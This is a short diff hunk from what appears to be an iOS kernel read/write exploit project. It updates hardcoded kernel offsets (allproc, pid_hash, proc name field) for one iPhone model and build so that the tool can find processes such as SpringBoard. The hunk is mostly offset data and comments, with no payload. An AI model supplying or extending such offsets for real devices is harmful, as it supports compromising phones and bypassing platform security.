@@ -277,13 +277,21 @@ KRWDuoRemoteCallOffsetsForCurrentTarget(void)
             offsets = kKRWDuoRemoteCallOffsets24A94425;
             /* iPhone16,2 / 24A446.  The 24A446 AppleH16ANEInterface kext is
              * the H18-layout kext shared with the iPhone18,1 port, so the H18
-             * thread geometry applies.  allproc follows the host_statistics64
-             * data window; pid_hash is the matching 24A446 data slot.
-             * platform_task_policy is still a placeholder for the kldsym
-             * resolve step and must be filled before the overlay path succeeds. */
-            offsets.allproc = UINT64_C(0xfffffff00b31da48);
+             * thread geometry applies.  allproc is the proclist head loaded by
+             * proc_iterate at 0xfffffff00acea2d0 (adrp 0xb364000 + 0x580);
+             * the earlier 0xb31da48 value was a guess and read zero on device.
+             * pid_hash is the matching 24A446 data slot.  platform_task_policy
+             * is still a placeholder for the kldsym resolve step and must be
+             * filled before the overlay path succeeds. */
+            offsets.allproc = UINT64_C(0xfffffff00b364580);
             offsets.pid_hash_descriptor = UINT64_C(0xfffffff00b3a4208);
             offsets.platform_task_policy = 0;
+            /* p_comm is 17 bytes at proc+0x55c; proc+0x56d is the 32-byte
+             * p_name (often a full path such as .../SpringBoard.app/SpringBoard).
+             * All target-name checks compare against "SpringBoard", so they
+             * must read p_comm.  Verified in the 24A446 stackshot/name code
+             * (add x1, proc, #0x56d with length 0x20, fallback #0x55c). */
+            offsets.proc_name = 0x55c;
             /* iPhone16,2 / 24A446 proc layout (xnu-8792/modern order):
              * p_list at 0x0 (le_next) / 0x8 (le_prev), p_pptr at 0x10,
              * p_proc_ro at 0x18, p_ppid at 0x20, p_pgrpid at 0x28,
